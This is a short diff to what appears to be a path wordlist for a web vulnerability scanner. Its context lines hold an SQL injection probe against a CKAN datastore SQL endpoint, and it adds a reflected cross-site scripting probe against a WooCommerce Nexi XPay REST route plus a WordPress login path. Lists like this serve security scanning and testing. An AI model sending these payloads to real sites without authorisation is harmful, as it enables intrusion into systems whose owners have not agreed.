@@ -350,3 +350,5 @@
 /cas/login
 /api/action/datastore_search_sql?sql=SELECT+ts_rewrite(%27a%27::tsquery,+%27SELECT+%27%27a%27%27::tsquery,+(SELECT+current_database())::tsquery%27)
 /config/runtime
+/?rest_route=/woocommerce-gateway-nexi-xpay/googlepay/panonly/1&id=1</script><img%20src=x%20onerror=alert(document.domain)>
+/wp-login.php
